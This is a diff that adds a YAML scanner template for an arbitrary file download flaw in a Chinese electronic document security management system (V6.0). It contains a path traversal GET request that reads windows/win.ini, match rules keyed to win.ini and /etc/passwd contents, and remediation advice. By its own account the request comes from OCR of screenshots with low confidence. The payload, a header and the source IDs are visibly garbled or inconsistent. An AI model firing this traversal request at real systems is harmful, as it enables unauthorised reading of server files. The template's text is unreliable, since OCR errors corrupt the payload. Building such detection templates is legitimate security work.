@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-20623'
+Name: '电子文档安全管理系统_V6.0存在任意文件下载'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/resources/backup//..5c..%5c..5c..a5c..a5c..%5c..a5c..a5cwindows/win.ini'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】电子文档安全管理系统_V6.0存在任意文件下载
+  【文章关键词】电子文档安全管理系统_V6.0存在任意文件下载
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743603242414947.png ---
+  电子文档安全管理系统
+  用户登录
+  用户名
+  密码
+  验证码
+  看不清整换一张
+  --- img 1743603244533817.png ---
+  请求
+  响应
+  美化
+  Raw
+  Hex
+  n
+  美化
+  Raw
+  Hex
+  页面染
+  n
+  GET/resources/backup//..5c..%5c..5c..a5c..a5c..%5c..a5c..a5cwindows/win.ini
+  HTTP/1.1
+  2Date:Sun,05Nov 2023 15:43:13 GMT
+  1HTTP/1.12000K
+  Host：......
+  Content-Type:application/octet-steam
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-41829）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=141829
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 电子文档安全管理系统_V6.0存在任意文件下载
+    Description: |
+      【语料描述】电子文档安全管理系统_V6.0存在任意文件下载
+      【文章关键词】电子文档安全管理系统_V6.0存在任意文件下载
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743603242414947.png ---
+      电子文档安全管理系统
+      用户登录
+      用户名
+      密码
+      验证码
+      看不清整换一张
+      --- img 1743603244533817.png ---
+      请求
+      响应
+      美化
+      Raw
+      Hex
+      n
+      美化
+      Raw
+      Hex
+      页面染
+      n
+      GET/resources/backup//..5c..%5c..5c..a5c..a5c..%5c..a5c..a5cwindows/win.ini
+      HTTP/1.1
+      2Date:Sun,05Nov 2023 15:43:13 GMT
+      1HTTP/1.12000K
+      Host：......
+      Content-Type:application/octet-steam
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-41829）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-41829, OCR)
+    Description: |
+      [Corpus-OCR] Arbitrary File Read / Path Traversal (xsssql aid-41829). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
